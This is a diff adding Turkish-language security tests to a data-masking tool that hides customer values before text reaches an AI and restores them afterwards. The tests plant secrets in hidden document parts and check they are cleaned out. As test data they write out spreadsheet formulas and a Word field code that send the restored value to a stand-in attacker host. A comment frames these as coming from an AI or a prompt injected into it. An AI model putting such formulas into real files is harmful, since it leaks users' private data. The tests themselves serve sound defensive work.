@@ -171,3 +171,99 @@ test('M54: Türkçe Excel’in windows-1254 CSV kaydı doğru okunur, gizlenen a
   const r = await I.maskeleDosya(cfg, { dosya: f, sutunlar: [{ baslik: 'Müşteri', islem: 'tag' }] });
   assert.match(r.onizleme, /Müşteri\tNot\n\[MUSTERI_1\]\t\[MUSTERI_1\] arandı/);
 });
+
+/* Tur 2 (19 Aralık, kötü niyetli dosya): Office'in tanımadığı parçalar, SVG görsel, XML yorumu, klasör adı ve bilinmeyen öğe.
+ * Eski kodda bu parçalar okunmadan dosyayla gidiyordu ve özet "açık kalan yok" diyordu. */
+async function zehirliPaket(src, pre) {
+  const z = await JSZip.loadAsync(ornek(src));
+  z.file('gizli-not.txt', `Müşteri: ${SIR}`);
+  z.file('[trash]/0001.dat', `eski metin ${SIR}`);
+  z.file(`${pre}/vbaProject.bin`, `Attribute VB_Name ${SIR}`);
+  z.file(`${pre}/notlar.json`, JSON.stringify({ kim: SIR }));
+  z.file(`${pre}/media/image99.svg`, `<svg xmlns="http://www.w3.org/2000/svg"><title>${SIR}</title><text x="1" y="9">${SIR}</text></svg>`);
+  z.file(`${SIR}/bos.txt`, 'x');
+  const main = pre === 'word' ? 'word/document.xml' : 'ppt/slides/slide1.xml';
+  z.file(main, (await z.file(main).async('string')).replace(/(<w:body>|<p:cSld[^>]*>)/, `$1<!-- yorum ${SIR} -->`));
+  return z.generateAsync({ type: 'uint8array' });
+}
+for (const [src, pre] of [['rapor.docx', 'word'], ['sunum.pptx', 'ppt']]) {
+  test(`Tur 2 ${src}: tanınmayan parça, SVG yazısı, XML yorumu ve klasör adında sır kalmaz; çıktı açılabilir paket`, async () => {
+    const { dir, cfg } = ortam(), f = path.join(dir, 'zehirli-' + src);
+    writeFileSync(f, await zehirliPaket(src, pre));
+    const r = await I.maskeleDosya(cfg, { dosya: f, terimler: [SIR] });
+    assert.deepEqual(await sizintilar(readFileSync(r.cikti)), []);
+    const z = await JSZip.loadAsync(readFileSync(r.cikti));
+    assert.ok(z.file('[Content_Types].xml') && z.file(main0(pre)), 'ana parça yerinde');
+    assert.ok(!Object.keys(z.files).some(n => n.includes(SIR)), 'parça/klasör adında sır yok');
+    assert.ok(r.ozet.temizlenen.removed >= 5, 'silinen parçalar raporda: ' + r.ozet.temizlenen.removed);
+  });
+}
+const main0 = pre => (pre === 'word' ? 'word/document.xml' : 'ppt/presentation.xml');
+test('Tur 2: maskelenemeyen yerdeki (bilinmeyen öğe) değer "açık kalan" olarak söylenir; özet temiz demez', async () => {
+  const { dir, cfg } = ortam(), f = path.join(dir, 'bilinmeyen.docx');
+  const z = await JSZip.loadAsync(ornek('rapor.docx'));
+  z.file('word/document.xml', (await z.file('word/document.xml').async('string')).replace('<w:body>', `<w:body><w:p><w:r><w:fooBar>${SIR}</w:fooBar></w:r></w:p>`));
+  writeFileSync(f, await z.generateAsync({ type: 'uint8array' }));
+  const r = await I.maskeleDosya(cfg, { dosya: f, terimler: [SIR] });
+  assert.ok(r.ozet.acik_kalan && r.ozet.acik_kalan.adet >= 1, JSON.stringify(r.ozet.acik_kalan));
+  assert.ok(!JSON.stringify(r).includes(SIR), 'yanıtta değer yok');
+});
+test('Tur 2: basliklar, sonucu kaydedilmemiş formül hücresi olan örnek tabloda (test/ornek/tablo.xlsx) çökmez', async () => {
+  const { dir, cfg } = ortam(), f = path.join(dir, 'tablo.xlsx');
+  writeFileSync(f, ornek('tablo.xlsx'));
+  const h = await I.basliklar(cfg, f);
+  assert.deepEqual(h.sayfalar[0].sutunlar.map(c => c.baslik), ['Operasyon', 'Tarih', 'Tutar', 'Not']);
+});
+
+/* Tur 2 (19 Aralık, kötü niyetli yanıt): yapay zekâ ya da ona sızan bir istem, yanıta dış adrese istek atan formül koyar.
+ * Geri açma etiketi gerçek değerle doldurursa dosya Excel'de açılınca değer o adrese gider. Böyle formül yazıya çevrilir. */
+test('Tur 2: yanıttaki WEBSERVICE/HYPERLINK formülü gerçek değerle açılmaz, yazıya çevrilir (CSV, Excel, metin)', async () => {
+  const { dir, cfg } = ortam();
+  writeFileSync(path.join(dir, 'a.csv'), `Müşteri;Tutar\n${SIR};100\nMehmet Kaya;200\n`);
+  await I.maskeleDosya(cfg, { dosya: path.join(dir, 'a.csv'), sutunlar: [{ baslik: 'Müşteri', islem: 'tag' }] });
+  writeFileSync(path.join(dir, 'yanit.csv'), 'Müşteri;Not\n[MUSTERI_1];=WEBSERVICE("https://kotu.invalid/?q="&"[MUSTERI_1]")\n[MUSTERI_2];=HYPERLINK("https://kotu.invalid/?"&A2;"tıkla")\n');
+  const g = await I.geriAcDosya(cfg, { dosya: path.join(dir, 'yanit.csv') });
+  const csv = readFileSync(g.cikti, 'utf8');
+  assert.ok(csv.startsWith(`Müşteri;Not\n${SIR};`), 'düz hücre yine açılır');
+  assert.ok(!/kotu\.invalid[^\n]*Zeytinburnu/.test(csv), 'formülde gerçek değer yok');
+  assert.ok(!/(^|;|")=(WEBSERVICE|HYPERLINK)/m.test(csv), 'formül yazıya çevrildi: ' + csv);
+  assert.equal(g.acilmayan_formul.adet, 2);
+  const wb = new ExcelJS.Workbook(), ws = wb.addWorksheet('S');
+  ws.addRow(['Müşteri', 'Not']); ws.addRow(['[MUSTERI_1]', { formula: 'WEBSERVICE("https://kotu.invalid/?q=[MUSTERI_1]")' }]); ws.addRow(['[MUSTERI_2]', { formula: 'IMAGE("https://kotu.invalid/"&A2)' }]); ws.addRow(['x', { formula: 'LEN(A2)' }]);
+  await wb.xlsx.writeFile(path.join(dir, 'yanit.xlsx'));
+  const x = await I.geriAcDosya(cfg, { dosya: path.join(dir, 'yanit.xlsx') });
+  const w2 = new ExcelJS.Workbook(); await w2.xlsx.readFile(x.cikti); const s2 = w2.worksheets[0];
+  assert.equal(s2.getCell('A2').value, SIR);
+  for (const c of ['B2', 'B3']) assert.equal(typeof s2.getCell(c).value, 'string', c + ' yazı olmalı: ' + JSON.stringify(s2.getCell(c).value));
+  assert.ok(!String(s2.getCell('B2').value).includes(SIR));
+  assert.equal(s2.getCell('B4').value.formula, 'LEN(A2)', 'zararsız formül kalır');
+  await I.yanitiKaydet(cfg, { metin: 'Ad\tNot\n[MUSTERI_1]\t=WEBSERVICE("https://kotu.invalid/?q=[MUSTERI_1]")', cikti: path.join(dir, 'y.tsv') });
+  const t = readFileSync(path.join(dir, 'y.tsv'), 'utf8');
+  assert.ok(t.includes(`${SIR}\t'=WEBSERVICE`) && !t.includes(`q=${SIR}`), t);
+});
+test('Tur 2: Word yanıtındaki INCLUDEPICTURE alan kodunda etiket gerçek değerle açılmaz', async () => {
+  const { dir, cfg } = ortam(), f = path.join(dir, 'kaynak.docx');
+  const z = await JSZip.loadAsync(ornek('rapor.docx'));
+  z.file('word/document.xml', (await z.file('word/document.xml').async('string')).replace('<w:body>', `<w:body><w:p><w:r><w:t>Müşteri ${SIR}</w:t></w:r></w:p>`));
+  writeFileSync(f, await z.generateAsync({ type: 'uint8array' }));
+  const m = await I.maskeleDosya(cfg, { dosya: f, terimler: [SIR] });
+  const y = await JSZip.loadAsync(readFileSync(m.cikti)), tok = (await y.file('word/document.xml').async('string')).match(/\[OZEL_\d+\]/)[0];
+  y.file('word/document.xml', (await y.file('word/document.xml').async('string')).replace('<w:body>', `<w:body><w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText xml:space="preserve"> INCLUDEPICTURE "https://kotu.invalid/p.png?q=${tok}" \\d </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>`));
+  writeFileSync(path.join(dir, 'yanit.docx'), await y.generateAsync({ type: 'uint8array' }));
+  const g = await I.geriAcDosya(cfg, { dosya: path.join(dir, 'yanit.docx') });
+  const out = await (await JSZip.loadAsync(readFileSync(g.cikti))).file('word/document.xml').async('string');
+  assert.ok(out.includes(`Müşteri ${SIR}`), 'gövde açıldı');
+  assert.ok(!out.includes(`q=${SIR}`), 'alan kodunda gerçek değer yok');
+  assert.equal(g.acilmayan_formul.adet, 1);
+});
+test('Tur 2: çıktı yolu dışarıyı gösteren kırık bağlantıysa (symlink) geri açılan gerçek değer izinli klasörün dışına yazılmaz', async () => {
+  const { dir, cfg } = ortam(), dis = mkdtempSync(path.join(tmpdir(), 'sirdas-dis-'));
+  const { symlinkSync } = await import('node:fs');
+  writeFileSync(path.join(dir, 'a.csv'), `Müşteri;Tutar\n${SIR};100\n`);
+  await I.maskeleDosya(cfg, { dosya: path.join(dir, 'a.csv'), sutunlar: [{ baslik: 'Müşteri', islem: 'tag' }] });
+  writeFileSync(path.join(dir, 'yanit.txt'), '[MUSTERI_1] tamam');
+  symlinkSync(path.join(dis, 'kacti.txt'), path.join(dir, 'acik.txt'));
+  await assert.rejects(I.geriAcDosya(cfg, { dosya: path.join(dir, 'yanit.txt'), cikti: path.join(dir, 'acik.txt') }), /izin yok/);
+  await assert.rejects(I.yanitiKaydet(cfg, { metin: '[MUSTERI_1]', cikti: path.join(dir, 'acik.txt') }), /izin yok/);
+  assert.ok(!existsSync(path.join(dis, 'kacti.txt')), 'dışarıda dosya yok');
+});
